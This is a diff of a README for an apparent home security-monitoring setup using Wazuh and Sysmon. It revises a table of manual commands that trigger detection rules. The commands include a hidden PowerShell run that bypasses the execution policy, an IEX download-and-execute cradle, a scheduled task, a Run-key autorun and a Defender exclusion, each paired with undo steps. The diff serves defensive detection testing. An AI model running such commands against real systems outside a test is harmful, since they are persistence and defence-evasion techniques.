@@ -16,7 +16,7 @@ Check a rule without touching the PC: paste a sample event into
 
 ## Manual tests (safe)
 
-Run these in a normal PowerShell window unless it says elevated. Undo steps are included.
+Run these from **cmd.exe** (or Win+R) unless it says otherwise, so each test starts a fresh process with a clean parent; undo steps are included. To see which rule an event hit, look the alert up in the dashboard or paste the event into `wazuh-logtest` on the manager.
 
 | Rule | What to run | Expected |
 |---|---|---|
@@ -26,8 +26,8 @@ Run these in a normal PowerShell window unless it says elevated. Undo steps are 
 | 100504 | `powershell -w hidden -ep bypass -c Get-Date` | Email: stealth or bypass options. |
 | 100511 | `powershell -c "IEX ((New-Object Net.WebClient).DownloadString('https://example.com'))"` (fails harmlessly, the page is not PowerShell) | Email: download cradle, from event 4104. |
 | 100542/100543 | `schtasks /create /tn HomeSocTest /tr "powershell -c Get-Date" /sc once /st 23:59` then `schtasks /delete /tn HomeSocTest /f` | Email: suspicious scheduled task. |
-| 100540 | `reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v HomeSocTest /d "%TEMP%\x.exe" /f` then `reg delete HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v HomeSocTest /f` | Email: autorun to a suspicious location. |
-| 100532 | Elevated: `Add-MpPreference -ExclusionPath C:\HomeSocTest` then `Remove-MpPreference -ExclusionPath C:\HomeSocTest` | Email from Sysmon (100532) and from Defender 5007 (100531). |
+| 100540 | In cmd.exe: `reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v HomeSocTest /d "%TEMP%\x.exe" /f` then `reg delete HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v HomeSocTest /f` (cmd expands `%TEMP%`; PowerShell does not) | Email: autorun to a suspicious location (via built-in 92302, reg.exe). |
+| 100532 | Elevated cmd.exe: `powershell -c "Add-MpPreference -ExclusionPath C:\HomeSocTest"` then `powershell -c "Remove-MpPreference -ExclusionPath C:\HomeSocTest"` | Email from Sysmon (100532) and from Defender event 5007 (100531). Typed straight into an open PowerShell window it starts no new process, so only 100531 fires. |
 
 ## Atomic Red Team
 
